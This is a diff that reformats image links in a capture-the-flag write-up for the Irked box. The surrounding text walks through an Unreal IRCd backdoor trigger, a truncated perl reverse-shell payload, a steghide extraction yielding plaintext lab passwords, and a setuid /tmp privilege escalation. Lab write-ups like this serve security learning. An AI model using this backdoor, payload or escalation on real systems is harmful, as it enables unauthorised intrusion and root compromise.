@@ -37,14 +37,14 @@ Service Info: Host: irked.htb; OS: Linux; CPE: cpe:/o:linux:linux_kernel
 
 ## Website
 
-![[Pasted image 20261220140742.png]]
+![](<images/Pasted image 20261220140742.png>)
 
 
 web is fairly simple and static and it points us towards the IRC ports so we gotta do some digging and reading to see how we can take advantage of this
 
 reading through documentations and videos about IRC we can succefully connect the IRC port and extract some banners for information
 
-![[Pasted image 20261220143407.png]]
+![](<images/Pasted image 20261220143407.png>)
 
 Unreal3.2.8.1 has a very old backdoor RCE that is very simple to exploit, doing some research we can find that we can once a user is created in the irc channel we can invoke AB; and incert any perl command we want, from that we can use msfvenom or websites like revshell to create our payload, I used msfvenom but revshells works just as fine
 
@@ -54,11 +54,11 @@ AB;perl -MIO -e '$p=fork;exit,if($p);foreach my $key(keys %ENV){if($ENV{$key}=~/
 
 after running that payload we will get a shell as the ircd user and we can move to enumerating for the next target and privesc
 
-![[Pasted image 20261220144838.png]]
+![](<images/Pasted image 20261220144838.png>)
 
  doing some poking around and grepping for passwords we can find the following file that we can actually read inside the other users home directiroy
 
-![[Pasted image 20261220145756.png]]
+![](<images/Pasted image 20261220145756.png>)
 
 UPupDOWNdownLRlrBAbaSSss
 
@@ -70,13 +70,13 @@ now the .backup file is pointing us to steganography and the only images that we
 steghide extract -sf irked.jpg -p UPupDOWNdownLRlrBAbaSSss
 ```
 
-![[Pasted image 20261220150543.png]]
+![](<images/Pasted image 20261220150543.png>)
 
 from the pass.txt we see that we get the following password
 
 Kab6h+m+bbp2J:HG
 
-![[Pasted image 20261220150642.png]]
+![](<images/Pasted image 20261220150642.png>)
 
  we can use it and see that we get djmardov's password
 
@@ -86,15 +86,15 @@ Kab6h+m+bbp2J:HG
 no sudo we can see if root is running any binaries
  running linpeas we can see that there are a few binaries with setuid permission on that we can leverage that I think are not default to linux I tried to match it with my own binaries in my vm and the one that stands out the most is the following one
 
-![[Pasted image 20261220152448.png]]
+![](<images/Pasted image 20261220152448.png>)
 
 
 we can try running it and see what happens
 
-![[Pasted image 20261220152528.png]]
+![](<images/Pasted image 20261220152528.png>)
 
-the error is exactly what we want, its looking for a file in /tmp that doesnt exist. and in theory we should just be able to make that file and just have it invoke /bin/bash and it should drop us into a root shell![[Pasted image 20261220152910.png]]
+the error is exactly what we want, its looking for a file in /tmp that doesnt exist. and in theory we should just be able to make that file and just have it invoke /bin/bash and it should drop us into a root shell![](<images/Pasted image 20261220152910.png>)
 
 and it did and we can grab root.txt
 
-![[Pasted image 20261220153327.png]]
+![](<images/Pasted image 20261220153327.png>)
